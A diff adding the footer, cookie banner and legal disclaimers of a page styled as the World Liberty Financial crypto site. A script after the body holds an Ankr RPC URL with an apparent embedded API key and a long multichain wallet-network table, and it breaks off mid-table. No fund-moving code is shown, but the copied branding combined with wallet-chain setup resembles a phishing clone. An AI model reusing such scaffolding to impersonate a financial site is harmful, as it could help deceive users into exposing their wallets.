+                    <div class="tw-flex tw-h-14 tw-items-center tw-justify-between tw-border-b tw-border-border tw-p-4">
+                        <h2 class="tw-text-lg tw-font-medium">This website uses cookies</h2><svg
+                            xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none"
+                            stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"
+                            class="lucide lucide-cookie tw-size-[1.2rem]" aria-hidden="true">
+                            <path d="M12 2a10 10 0 1 0 10 10 4 4 0 0 1-5-5 4 4 0 0 1-5-5"></path>
+                            <path d="M8.5 8.5v.01"></path>
+                            <path d="M16 15.5v.01"></path>
+                            <path d="M12 12v.01"></path>
+                            <path d="M11 17v.01"></path>
+                            <path d="M7 14v.01"></path>
+                        </svg>
+                    </div>
+                    <div class="tw-p-4">
+                        <p class="tw-break-words tw-text-start tw-text-sm tw-font-normal">We use cookies and tracking
+                            technologies to enhance your experience and analyze site usage. Click "Accept" to allow all
+                            cookies and tracking technologies or "Reject" to decline non-essential cookies. Learn more
+                            in our<!-- --> <a
+                                class="tw-outline-none focus-visible:tw-shadow-button-focus-simple tw-underline hover:tw-text-white"
+                                href="/privacy.html">Privacy Policy</a></p>
+                    </div>
+                    <div class="tw-flex tw-gap-2 tw-border-t tw-border-border tw-bg-background/20 tw-p-4 tw-py-5">
+                        <button
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-text-sm tw-font-semibold tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-10 tw-px-3.5 tw-py-2.5 tw-border tw-border-border-brand tw-bg-background-button tw-bg-gradient-to-b tw-from-white/30 tw-to-white/0 tw-text-black tw-shadow-button hover:tw-border-border-button-hover hover:tw-bg-background-button-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-border-border-disabled-subtle disabled:tw-bg-background-disabled disabled:tw-from-white/20 disabled:tw-text-foreground-disabled tw-flex-1"
+                            data-pw="approve-button">Accept</button><button
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-text-sm tw-font-semibold tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-10 tw-px-3.5 tw-py-2.5 tw-border tw-border-border-button-secondary tw-bg-background-button-secondary tw-text-foreground-button-secondary tw-shadow-button-secondary hover:tw-border-border-button-secondary-hover hover:tw-bg-background-button-secondary-hover hover:tw-text-foreground-button-secondary-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-border-border-disabled-subtle disabled:tw-bg-background-disabled disabled:tw-text-foreground-disabled disabled:tw-shadow-none tw-flex-1"
+                            data-pw="decline-button">Reject</button>
+                    </div>
+                </div>
+            </div>
+        </div><!--/$-->
+        <div class="tw-mx-auto tw-max-w-6xl tw-pt-10 md:tw-pt-16 2xl:tw-pt-20" data-pw="footer">
+            <div data-orientation="horizontal" role="none"
+                class="tw-shrink-0 tw-w-full tw-h-[1.5px] tw-bg-footer-line-gradient"></div>
+            <footer
+                class="tw-flex tw-flex-col tw-gap-10 tw-bg-background tw-px-4 tw-pb-8 tw-pt-20 sm:tw-pb-0 md:tw-px-6 xl:tw-gap-20 xl:tw-px-0"
+                data-pw="footer-container">
+                <div
+                    class="tw-grid tw-grid-cols-2 tw-gap-x-2 tw-gap-y-10 sm:tw-grid-cols-3 sm:tw-gap-x-3 md:tw-gap-x-0 xl:tw-grid-cols-5">
+                    <div class="tw-flex tw-flex-col tw-items-start tw-gap-3" data-pw="footer-section-usd1"><span
+                            class="tw-text-xs tw-font-normal tw-text-primary">USD1</span><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-usd1-item-overview" href="/usd1.html">Overview</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-usd1-item-providers" href="/providers.html">Providers</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-usd1-item-bridge" href="/bridge.html">Bridge</a><button
+                            class="tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-cursor-not-allowed tw-flex tw-items-center tw-gap-1 tw-text-xs"
+                            disabled="" data-pw="footer-disabled-item-exchange">Exchange<div
+                                class="tw-inline-flex tw-items-center tw-justify-center tw-border tw-text-sm tw-font-medium tw-transition-colors tw-rounded-full tw-shadow-none tw-h-5 tw-px-2 tw-py-px !tw-text-xs tw-border-utility-gray-200 tw-bg-utility-gray-50 tw-text-utility-gray-700">
+                                Soon</div></button></div>
+                    <div class="tw-flex tw-flex-col tw-items-start tw-gap-3" data-pw=""><span
+                            class="tw-text-xs tw-font-normal tw-text-primary">Apps &amp; Protocols</span><button
+                            class="tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-cursor-not-allowed tw-flex tw-items-center tw-gap-1 tw-text-xs"
+                            disabled="" data-pw="footer-disabled-item-wlfi-app">WLFI App<div
+                                class="tw-inline-flex tw-items-center tw-justify-center tw-border tw-text-sm tw-font-medium tw-transition-colors tw-rounded-full tw-shadow-none tw-h-5 tw-px-2 tw-py-px !tw-text-xs tw-border-utility-gray-200 tw-bg-utility-gray-50 tw-text-utility-gray-700">
+                                Soon</div></button><button
+                            class="tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-cursor-not-allowed tw-flex tw-items-center tw-gap-1 tw-text-xs"
+                            disabled="" data-pw="footer-disabled-item-lend-&amp;-borrow">Lend &amp; Borrow<div
+                                class="tw-inline-flex tw-items-center tw-justify-center tw-border tw-text-sm tw-font-medium tw-transition-colors tw-rounded-full tw-shadow-none tw-h-5 tw-px-2 tw-py-px !tw-text-xs tw-border-utility-gray-200 tw-bg-utility-gray-50 tw-text-utility-gray-700">
+                                Soon</div></button></div>
+                    <div class="tw-flex tw-flex-col tw-items-start tw-gap-3" data-pw="footer-section-wlfi"><span
+                            class="tw-text-xs tw-font-normal tw-text-primary">WLFI</span><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-wlfi-item-unlock-$wlfi" href="/unlock.html">Unlock $WLFI</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-wlfi-item-trade-$wlfi" href="/trade.html">Trade $WLFI</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-wlfi-item-$wlfi-governance" href="/governance.html">$WLFI Governance</a></div>
+                    <div class="tw-flex tw-flex-col tw-items-start tw-gap-3" data-pw="footer-section-company"><span
+                            class="tw-text-xs tw-font-normal tw-text-primary">Company</span><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-company-item-about" href="/about.html">About</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-company-item-brand-assets" href="/brand.html">Brand Assets</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-company-item-contact-us" href="/contact.html">Contact us</a></div>
+                    <div class="tw-flex tw-flex-col tw-items-start tw-gap-3" data-pw="footer-section-legal"><span
+                            class="tw-text-xs tw-font-normal tw-text-primary">Legal</span><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-legal-item-privacy-policy" href="/privacy.html">Privacy Policy</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-legal-item-california-privacy-notice"
+                            href="/">California Privacy Notice</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-legal-item-terms-of-service" href="/terms.html">Terms of Service</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-legal-item-wlfi-token-use-and-acquisition-t&amp;cs" href="/wlfi/terms.html">WLFI
+                            Token Use and Acquisition T&amp;Cs</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-legal-item-wlfi-risk-disclosures" href="/wlfi/risk-disclosures.html">WLFI Risk
+                            Disclosures</a><a
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="footer-legal-item-usd1-risk-disclosures" href="/usd1/risk-disclosures.html">USD1 Risk
+                            Disclosures</a><button
+                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-h-fit tw-p-0 tw-bg-transparent tw-font-normal tw-text-foreground-button-ghost-tertiary hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-text-xs"
+                            data-pw="manage-analytics-button">Manage analytics</button></div>
+                </div>
+                <div class="tw-flex tw-flex-col tw-text-xs tw-text-placeholder">
+                    <ol class="tw-list-outside tw-list-decimal tw-space-y-2 tw-pl-4">
+                        <li id="disclaimer-1">This service is a third party service provided solely by Uniswap directly
+                            between wallet holders and Uniswap. Uniswap is not offered, managed, or controlled in any
+                            way by WLFI. By using Uniswap to exchange $WLFI, you expressly agree that you have read,
+                            understand, and accept all the applicable terms, conditions and risks that may apply to your
+                            use of Uniswap.</li>
+                    </ol><br><br>
+                    <p>No legal, tax, investment, or other advice is provided by any entity. Please consult your legal,
+                        tax and investment professionals for questions about your specific circumstances. Digital assets
+                        are subject to several risks, including price volatility. Transacting in digital assets could
+                        result in significant losses and may not be suitable for some consumers. Digital asset markets
+                        and exchanges are not regulated with the same controls or customer protections available with
+                        other forms of financial products and are subject to an evolving regulatory environment. Digital
+                        assets do not have legal tender status and are not covered by deposit protection insurance. The
+                        past performance of a digital asset is not a guide to future performance, nor is it a reliable
+                        indicator of future results or performance. Information is provided for informational purposes
+                        only and is not investment advice or a recommendation to buy, sell, hold, stake or otherwise
+                        transact in any digital asset.</p><br>
+                    <p>Access to the services described on this website may be restricted by laws and regulations in
+                        certain jurisdictions. Applicable legal requirements may prevent certain visitors from being
+                        solicited or offered certain services. Please note that the services described on this website
+                        are intended to inform eligible customers and do not constitute an offer to transact business
+                        with any person in any jurisdiction where such an offer would be considered unlawful. If you
+                        choose to access this website, you do so at your own initiative and risk and confirm your
+                        understanding that services described herein are only intended to be offered to eligible
+                        customers.</p><br>
+                    <p>Third party applications may be accessed through the website. Third party applications are not
+                        offered, managed, or controlled in any way by World Liberty Financial, Inc. or affiliated
+                        entities. By using third party applications through this website, you expressly agree that you
+                        have read, understand, and accept all the applicable terms, conditions and risks that may apply
+                        to your use of those third party applications.</p><br>
+                    <p>DT Marks DEFI LLC, an entity affiliated with Donald J. Trump and certain of his family members,
+                        owns approximately 38% of the equity interests in WLF Holdco LLC, which holds the only
+                        membership interest in World Liberty Financial, Inc., a Delaware non-stock corporation and which
+                        is developing the WLF protocol and operates the WLF governance platform. WLF Holdco LLC holds
+                        all of the rights to net protocol revenues from the WLF protocol (other than net proceeds from
+                        the sale of $WLFI tokens) pursuant to the terms of agreements with World Liberty Financial, Inc.
+                        None of Donald J. Trump, his family members or any director, officer or employee of Trump
+                        Organization or of DT Marks LLC is an officer, director or employee of, WLF Holdco LLC or World
+                        Liberty Financial, Inc. DT Marks DEFI LLC along with certain family members of Donald J. Trump
+                        also holds 22.5 billion $WLFI tokens, and DT Marks DEFI LLC is entitled to receive fees from
+                        World Liberty Financial, Inc. pursuant to a service agreement, equal to 75% of $WLFI token sale
+                        proceeds after deduction of agreed reserves, expenses and other amounts. Any references to or
+                        quotes or imagery attributed to or associated with Donald J. Trump or his family members should
+                        not be construed as an endorsement or representation or warranty with respect to any product or
+                        service offering. $WLFI tokens and use of the WLF protocol and governance platform are initially
+                        offered and sold solely by World Liberty Financial, Inc. or its affiliates. WLF Holdco LLC, DT
+                        Marks DEFI LLC, World Liberty Financial, Inc., the WLF protocol, the WLF governance platform and
+                        $WLFI tokens are not political or associated with any political campaign.</p>
+                </div><img alt="World Liberty Financial Text" loading="lazy" width="1120" height="314" decoding="async"
+                    data-nimg="1" class="tw-mx-auto" style="color:transparent" src="/images/landing/footer-text.svg">
+                <div
+                    class="tw-flex tw-flex-col tw-gap-4 tw-border-t tw-border-border-secondary tw-py-4 sm:tw-flex-row sm:tw-justify-between">
+                    <p class="tw-text-xs tw-font-normal tw-text-placeholder">© <!-- -->2025<!-- --> World Liberty
+                        Financial, Inc. All rights reserved.</p>
+                    <div class="tw-flex tw-items-center tw-gap-4"><a
+                            class="tw-outline-none focus-visible:tw-shadow-button-focus-simple tw-group"
+                            aria-label="Visit our X/Twitter page" data-pw="footer-social-item-x/twitter" target="_blank"
+                            href="https://x.com/worldlibertyfi"><svg fill="none" height="20" viewBox="0 0 20 20"
+                                width="20" xmlns="http://www.w3.org/2000/svg"
+                                class="tw-size-5 tw-text-foreground-quinary group-hover:tw-text-foreground-brand">
+                                <title>Twitter icon</title>
+                                <g clip-path="url(#clip0_1150_23060)">
+                                    <g clip-path="url(#clip1_1150_23060)">
+                                        <path clip-rule="evenodd"
+                                            d="M13.2879 19.1667L8.66337 12.5751L2.87405 19.1667H0.424805L7.57674 11.0259L0.424805 0.833344H6.71309L11.0717 7.04586L16.5327 0.833344H18.982L12.1619 8.59708L19.5762 19.1667H13.2879ZM16.0154 17.3084H14.3665L3.93176 2.69168H5.58092L9.7601 8.54431L10.4828 9.5599L16.0154 17.3084Z"
+                                            fill="currentColor" fill-rule="evenodd"></path>
+                                    </g>
+                                </g>
+                                <defs>
+                                    <clipPath id="clip0_1150_23060">
+                                        <rect fill="white" height="20" width="20"></rect>
+                                    </clipPath>
+                                    <clipPath id="clip1_1150_23060">
+                                        <rect fill="white" height="20" width="20"></rect>
+                                    </clipPath>
+                                </defs>
+                            </svg><span class="tw-sr-only">Visit our <!-- -->X/Twitter<!-- --> page</span></a><a
+                            class="tw-outline-none focus-visible:tw-shadow-button-focus-simple tw-group"
+                            aria-label="Visit our Telegram page" data-pw="footer-social-item-telegram" target="_blank"
+                            href="https://t.me/defiant1s"><svg fill="none" height="16" viewBox="0 0 19 16" width="19"
+                                xmlns="http://www.w3.org/2000/svg"
+                                class="tw-size-5 tw-text-foreground-quinary group-hover:tw-text-foreground-brand">
+                                <title>Telegram icon</title>
+                                <path
+                                    d="M1.16486 6.96804C1.16486 6.96804 9.5681 3.45574 12.4825 2.21897C13.5997 1.72431 17.3884 0.141238 17.3884 0.141238C17.3884 0.141238 19.1371 -0.551294 18.9914 1.13064C18.9428 1.82324 18.5542 4.2472 18.1656 6.8691C17.5827 10.5793 16.9513 14.6358 16.9513 14.6358C16.9513 14.6358 16.8541 15.7736 16.0284 15.9715C15.2026 16.1694 13.8425 15.279 13.5997 15.081C13.4054 14.9327 9.95667 12.7065 8.69376 11.6182C8.35373 11.3214 7.96517 10.7278 8.7423 10.0352C10.491 8.40267 12.5796 6.37444 13.8425 5.08824C14.4255 4.49457 15.0083 3.10944 12.5796 4.79137C9.13093 7.2154 5.73078 9.49101 5.73078 9.49101C5.73078 9.49101 4.95358 9.98567 3.49639 9.54044C2.03913 9.09527 0.339054 8.5016 0.339054 8.5016C0.339054 8.5016 -0.826645 7.75957 1.16486 6.96804Z"
+                                    fill="currentColor"></path>
+                            </svg><span class="tw-sr-only">Visit our <!-- -->Telegram<!-- --> page</span></a><a
+                            class="tw-outline-none focus-visible:tw-shadow-button-focus-simple tw-group"
+                            aria-label="Visit our LinkedIn page" data-pw="footer-social-item-linkedin" target="_blank"
+                            href="https://www.linkedin.com/company/worldlibertyfi/"><svg fill="none" height="16"
+                                viewBox="0 0 19 16" width="19" xmlns="http://www.w3.org/2000/svg"
+                                class="tw-size-5 tw-text-foreground-quinary group-hover:tw-text-foreground-brand">
+                                <title>Linkedin icon</title>
+                                <path
+                                    d="M18.5195 0H1.47656C0.660156 0 0 0.644531 0 1.44141V18.5547C0 19.3516 0.660156 20 1.47656 20H18.5195C19.3359 20 20 19.3516 20 18.5586V1.44141C20 0.644531 19.3359 0 18.5195 0ZM5.93359 17.043H2.96484V7.49609H5.93359V17.043ZM4.44922 6.19531C3.49609 6.19531 2.72656 5.42578 2.72656 4.47656C2.72656 3.52734 3.49609 2.75781 4.44922 2.75781C5.39844 2.75781 6.16797 3.52734 6.16797 4.47656C6.16797 5.42188 5.39844 6.19531 4.44922 6.19531ZM17.043 17.043H14.0781V12.4023C14.0781 11.2969 14.0586 9.87109 12.5352 9.87109C10.9922 9.87109 10.7578 11.0781 10.7578 12.3242V17.043H7.79688V7.49609H10.6406V8.80078H10.6797C11.0742 8.05078 12.043 7.25781 13.4844 7.25781C16.4883 7.25781 17.043 9.23438 17.043 11.8047V17.043Z"
+                                    fill="currentColor"></path>
+                            </svg><span class="tw-sr-only">Visit our <!-- -->LinkedIn<!-- --> page</span></a></div>
+                </div>
+            </footer>
+        </div>
+    </div>
+    <div id="toast"></div>
+    <section aria-label="Notifications alt+T" tabindex="-1" aria-live="polite" aria-relevant="additions text"
+        aria-atomic="false"></section>
+
+
+</body>
+<script>
+    function showToast(message, active) {
+        if (active) {
+            const toast = document.getElementById("toast");
+            toast.className = "show";
+            toast.innerText = message
+        }else{
+            toast.className = ""
+        }
+    }
+</script>
+<script>
+
+    const RPC_URL = "https://rpc.ankr.com/multichain/735881e9129d2ad07630588805e6e66e9ddf701cce8d4c211686aeee4edb0215";
+
+    const CHAINS = {
+        eth: { chainId: "0x1", chainName: "ethereum", rpcUrls: ["https://eth.llamarpc.com"], blockExplorerUrls: ["https://etherscan.io"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        quebetics: { chainId: "0x237E", chainName: "qubetics", rpcUrls: ["https://rpc.qubetics.com"], blockExplorerUrls: ["https://ticsscan.com"], nativeCurrency: { name: "TICS", symbol: "TICS", decimals: 18 } },
+        bsc: { chainId: "0x38", chainName: "bsc", rpcUrls: ["https://bsc-dataseed.binance.org"], blockExplorerUrls: ["https://bscscan.com"], nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 } },
+        polygon: { chainId: "0x89", chainName: "polygon", rpcUrls: ["https://polygon-rpc.com"], blockExplorerUrls: ["https://polygonscan.com"], nativeCurrency: { name: "Matic", symbol: "MATIC", decimals: 18 } },
+        arbitrum: { chainId: "0xa4b1", chainName: "arbitrum", rpcUrls: ["https://arb1.arbitrum.io/rpc"], blockExplorerUrls: ["https://arbiscan.io"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        optimism: { chainId: "0xa", chainName: "optimism", rpcUrls: ["https://mainnet.optimism.io"], blockExplorerUrls: ["https://optimistic.etherscan.io"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        base: { chainId: "0x2105", chainName: "base", rpcUrls: ["https://mainnet.base.org"], blockExplorerUrls: ["https://basescan.org"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        avalanche: { chainId: "0xa86a", chainName: "avalanche", rpcUrls: ["https://api.avax.network/ext/bc/C/rpc"], blockExplorerUrls: ["https://snowtrace.io"], nativeCurrency: { name: "Avalanche", symbol: "AVAX", decimals: 18 } },
+        fantom: { chainId: "0xfa", chainName: "fantom", rpcUrls: ["https://rpc.ftm.tools"], blockExplorerUrls: ["https://ftmscan.com"], nativeCurrency: { name: "Fantom", symbol: "FTM", decimals: 18 } },
+        gnosis: { chainId: "0x64", chainName: "gnosis", rpcUrls: ["https://rpc.gnosischain.com"], blockExplorerUrls: ["https://gnosisscan.io"], nativeCurrency: { name: "xDAI", symbol: "xDAI", decimals: 18 } },
+        celo: { chainId: "0xa4ec", chainName: "celo", rpcUrls: ["https://forno.celo.org"], blockExplorerUrls: ["https://celoscan.io"], nativeCurrency: { name: "Celo", symbol: "CELO", decimals: 18 } },
+        cronos: { chainId: "0x19", chainName: "cronos", rpcUrls: ["https://evm.cronos.org"], blockExplorerUrls: ["https://cronoscan.com"], nativeCurrency: { name: "Cronos", symbol: "CRO", decimals: 18 } },
+        harmony: { chainId: "0x63564c40", chainName: "harmony", rpcUrls: ["https://api.harmony.one"], blockExplorerUrls: ["https://explorer.harmony.one"], nativeCurrency: { name: "Harmony", symbol: "ONE", decimals: 18 } },
+        moonbeam: { chainId: "0x504", chainName: "moonbeam", rpcUrls: ["https://rpc.api.moonbeam.network"], blockExplorerUrls: ["https://moonscan.io"], nativeCurrency: { name: "Glimmer", symbol: "GLMR", decimals: 18 } },
+        moonriver: { chainId: "0x505", chainName: "moonriver", rpcUrls: ["https://rpc.api.moonriver.moonbeam.network"], blockExplorerUrls: ["https://moonriver.moonscan.io"], nativeCurrency: { name: "Moonriver", symbol: "MOVR", decimals: 18 } },
+        zkSync: { chainId: "0x144", chainName: "zksync", rpcUrls: ["https://mainnet.era.zksync.io"], blockExplorerUrls: ["https://explorer.zksync.io"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        linea: { chainId: "0xe708", chainName: "linea", rpcUrls: ["https://rpc.linea.build"], blockExplorerUrls: ["https://lineascan.build"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        scroll: { chainId: "0x82750", chainName: "scroll", rpcUrls: ["https://rpc.scroll.io"], blockExplorerUrls: ["https://scrollscan.com"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        manta: { chainId: "0xa9", chainName: "manta", rpcUrls: ["https://pacific-rpc.manta.network/http"], blockExplorerUrls: ["https://pacific-explorer.manta.network"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        berachain: { chainId: "0x138de", chainName: "berachain", rpcUrls: ["https://rpc.berachain.com"], blockExplorerUrls: ["https://berascan.com"], nativeCurrency: { name: "Bera", symbol: "BERA", decimals: 18 } },
+        sonic: { chainId: "0x92", chainName: "sonic", rpcUrls: ["https://sonic.rpc.com"], blockExplorerUrls: ["https://sonicscan.com"], nativeCurrency: { name: "Sonic", symbol: "S", decimals: 18 } },
+        mode: { chainId: "0x868b", chainName: "mode", rpcUrls: ["https://rpc.mode.xyz"], blockExplorerUrls: ["https://scan.mode.xyz"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        evmos: { chainId: "0x2329", chainName: "evmos", rpcUrls: ["https://eth.bd.evmos.org:8545"], blockExplorerUrls: ["https://evm.evmos.org"], nativeCurrency: { name: "Evmos", symbol: "EVMOS", decimals: 18 } },
+        dogechain: { chainId: "0x7d0", chainName: "dogechain", rpcUrls: ["https://rpc.dogechain.dog"], blockExplorerUrls: ["https://explorer.dogechain.dog"], nativeCurrency: { name: "Dogecoin", symbol: "DOGE", decimals: 18 } },
+        telos: { chainId: "0x28", chainName: "telos", rpcUrls: ["https://rpc1.telos.net/evm"], blockExplorerUrls: ["https://teloscan.io"], nativeCurrency: { name: "Telos", symbol: "TLOS", decimals: 18 } },
+        metis: { chainId: "0x440", chainName: "metis", rpcUrls: ["https://andromeda.metis.io/?owner=1088"], blockExplorerUrls: ["https://andromeda-explorer.metis.io"], nativeCurrency: { name: "Metis", symbol: "METIS", decimals: 18 } },
+        boba: { chainId: "0x120", chainName: "boba", rpcUrls: ["https://mainnet.boba.network"], blockExplorerUrls: ["https://bobascan.com"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        aurora: { chainId: "0x4e454152", chainName: "aurora", rpcUrls: ["https://mainnet.aurora.dev"], blockExplorerUrls: ["https://aurorascan.dev"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } },
+        astar: { chainId: "0x250", chainName: "astar", rpcUrls: ["https://rpc.astar.network"], blockExplorerUrls: ["https://blockscout.com/astar"], nativeCurrency: { name: "Astar", symbol: "ASTR", decimals: 18 } },
+        klaytn: { chainId: "0x2019", chainName: "klaytn", rpcUrls: ["https://public-node-api.klaytnapi.com/v1/cypress"], blockExplorerUrls: ["https://scope.klaytn.com"], nativeCurrency: { name: "KLAY", symbol: "KLAY", decimals: 18 } },
